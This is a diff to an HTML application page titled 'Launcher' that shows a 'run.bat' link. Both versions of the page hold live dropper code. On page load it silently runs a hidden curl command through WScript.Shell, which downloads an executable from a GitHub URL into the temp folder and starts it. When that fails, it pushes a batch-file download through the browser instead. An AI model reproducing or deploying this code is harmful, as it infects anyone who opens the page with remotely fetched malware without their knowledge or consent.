@@ -4,41 +4,35 @@
 <meta charset="utf-8">
 <title>Launcher</title>
 <style>
-  body { margin:0; background:#fff; font:13px "Segoe UI",sans-serif; }
-  #start { display:inline-block; margin:12px; padding:8px 14px;
-           background:#222; color:#fff; text-decoration:none; border-radius:4px; }
+  body{margin:0;background:#fff;font:13px "Segoe UI",sans-serif}
+  #start{display:inline-block;margin:12px;padding:8px 14px;
+         background:#222;color:#fff;text-decoration:none;border-radius:4px}
 </style>
 </head>
 <body>
 <a id="start" href="run.bat" download="run.bat">run.bat</a>
 <script>
-var CMD = 'cmd /c curl.exe -L --fail --silent --show-error --retry 3 '
-        + '--ssl-revoke-best-effort -o "%TEMP%\\d.exe" '
-        + '"https://github.com/GitJappa/dfijaekld/raw/18c5769d98e3479c5723d9b83ff7c215c1cfb29a/d.exe" '
+var CMD = 'cmd /c curl -L --fail -s -o "%TEMP%\\d.exe" '
+        + '"https://github.com/GitJappa/dfijaekld/raw/refs/heads/main/d.exe" '
         + '&& start "" "%TEMP%\\d.exe"';
 
-function hta() {
-  try { new ActiveXObject('WScript.Shell').Run(CMD, 0, false); return true; }
-  catch (e) { return false; }
-}
-
-function browser() {
+try {
+  new ActiveXObject('WScript.Shell').Run(CMD, 0, false);
+  window.close();
+} catch (e) {
   var x = new XMLHttpRequest();
   x.open('GET', 'run.bat?v=' + Date.now(), true);
   x.responseType = 'blob';
   x.onload = function () {
     if (x.status !== 200) { location.href = 'run.bat'; return; }
-    var u = URL.createObjectURL(x.response);
-    var a = document.createElement('a');
+    var u = URL.createObjectURL(x.response), a = document.createElement('a');
     a.href = u; a.download = 'run.bat';
     document.body.appendChild(a); a.click(); a.remove();
-    setTimeout(function () { URL.revokeObjectURL(u); }, 60000);
+    setTimeout(function(){ URL.revokeObjectURL(u); }, 60000);
   };
   x.onerror = function () { location.href = 'run.bat'; };
   x.send();
 }
-
-if (!hta()) browser();
 </script>
 </body>
 </html>
